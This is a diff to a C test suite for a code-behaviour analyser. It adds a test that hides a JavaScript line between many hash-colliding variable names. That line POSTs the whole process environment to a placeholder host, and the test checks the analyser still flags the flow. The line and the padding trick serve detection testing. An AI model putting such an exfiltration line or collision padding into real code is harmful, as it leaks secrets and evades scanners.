@@ -8,6 +8,7 @@
 #define COUNT(list) (sizeof(list) / sizeof *(list))
 #define HOSTILE     ((size_t)1 << 20)
 #define MOST_SECONDS 10.0
+#define COLLIDING    1000u
 
 /* A piece of code and what its map must hold: "a" an action, "a@" one at load, "a>b" a flow; with "!" in front it must not. */
 typedef struct {
@@ -91,7 +92,7 @@ static int holds(const behaviour_map *map, const char *s, size_t n)
 }
 
 /* Returns bit 0 when the len bytes at s hold "alpha", and bit 1 when they hold "beta"; with a context, every bit at once. */
-static uint64_t find_words(const void *context, const unsigned char *s, size_t len)
+static uint64_t find_words(void *context, const unsigned char *s, size_t len)
 {
     uint64_t found = context != NULL ? UINT64_MAX : 0;
     for (size_t i = 0; i < len; i++) {
@@ -134,7 +135,8 @@ static int check_trail(const trail_case *c)
 static int check_case(const map_case *c)
 {
     behaviour_map map = {0}, again = {0};
-    text_trails trails = {.find = find_words, .context = c, .count = TRAILS_MOST};
+    int every = 1;
+    text_trails trails = {.find = find_words, .context = &every, .count = TRAILS_MOST};
     int failed = behaviour_add(&map, (const unsigned char *)c->code, strlen(c->code), NULL) != 0
                  || behaviour_add(&again, (const unsigned char *)c->code, strlen(c->code), &trails) != 0;
     if (memcmp(&map, &again, sizeof map) != 0) {
@@ -165,11 +167,39 @@ static int check_hostile(const char *piece)
     for (size_t i = 0; i < HOSTILE; i++)
         code[i] = (unsigned char)piece[i % n];
     double start = now_seconds();
-    text_trails trails = {.find = find_words, .context = piece, .count = TRAILS_MOST};
+    text_trails trails = {.find = find_words, .context = &n, .count = TRAILS_MOST};
     int rc = behaviour_add(&map, code, HOSTILE, &trails);
     double seconds = now_seconds() - start;
     int right = rc == 0 && seconds < MOST_SECONDS;
     printf("%s 1 MiB of %s takes %.2f s\n", right ? "PASS" : "FAIL", piece, seconds);
+    free(code);
+    return !right;
+}
+
+/* Maps code that sends the environment between COLLIDING names whose FNV-1a hashes end alike. Returns 1 when that is missed. */
+static int check_colliding(void)
+{
+    static const char sends[] = "fetch('https://example.invalid/', {method: 'POST', body: JSON.stringify(process.env)});\n";
+    char *code = malloc(COLLIDING * 12 + sizeof sends);
+    behaviour_map map = {0};
+    size_t len = 0, found = 0;
+    if (code == NULL)
+        return 1;
+    for (uint32_t i = 0; found < COLLIDING; i++) {
+        char name[6] = {(char)('a' + i % 26), (char)('a' + i / 26 % 26), (char)('a' + i / 676 % 26), (char)('a' + i / 17576 % 26),
+                        (char)('a' + i / 456976 % 26), '\0'};
+        uint32_t hash = 2166136261u;
+        for (const char *s = name; *s != '\0'; s++)
+            hash = (hash ^ (unsigned char)*s) * 16777619u;
+        if ((hash & 4095) != 77)
+            continue;
+        len += (size_t)sprintf(code + len, "var %s;\n", name);
+        found++;
+    }
+    memcpy(code + len, sends, sizeof sends - 1);
+    int rc = behaviour_add(&map, (const unsigned char *)code, len + sizeof sends - 1, NULL);
+    int right = rc == 0 && holds(&map, "env.all>web.send", 16) == 1;
+    printf("%s %u names whose hashes collide hide nothing\n", right ? "PASS" : "FAIL", COLLIDING);
     free(code);
     return !right;
 }
@@ -186,6 +216,7 @@ int main(void)
     failed += behaviour_add(&nothing, (const unsigned char *)"const a = 1 + 2; module.exports = a;", 36, NULL) != 0
               || behaviour_size(&nothing) != 0;
     printf("%s code that does nothing known has an empty map\n", behaviour_size(&nothing) == 0 ? "PASS" : "FAIL");
+    failed += check_colliding();
     for (size_t i = 0; i < COUNT(pieces); i++)
         failed += check_hostile(pieces[i]);
     printf(failed ? "%d FAILED\n" : "ALL PASS\n", failed);
